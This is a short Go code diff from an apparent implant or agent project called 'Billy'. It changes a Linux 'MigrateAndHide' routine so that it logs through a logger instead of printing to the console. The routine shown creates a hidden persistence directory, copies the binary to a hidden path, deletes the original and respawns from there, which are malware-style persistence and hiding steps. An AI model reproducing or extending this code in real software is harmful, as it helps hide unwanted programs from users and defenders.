@@ -4,6 +4,7 @@
 package masquerading
 
 import (
+	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
 	"fmt"
 	"os"
@@ -20,7 +21,7 @@ func newMasquerading() Masquerading {
 }
 
 func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
-	fmt.Println("[*] Stage 2: Migrating to persistent location")
+	logger.Info("[*] Stage 2: Migrating to persistent location")
 
 	err := os.MkdirAll(constants.PersistenceDir_Linux, 0700)
 	if err != nil {
@@ -55,8 +56,8 @@ func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
 		os.Remove(originalPath)
 	}
 
-	fmt.Printf("[+] Copied to: %s\n", constants.HiddenPath_Linux)
-	fmt.Println("[*] Respawning from new location...")
+	logger.Info(fmt.Sprintf("[+] Copied to: %s\n", constants.HiddenPath_Linux))
+	logger.Info("[*] Respawning from new location...")
 
 	cmd := exec.Command(constants.HiddenPath_Linux)
 	cmd.Stdin = nil
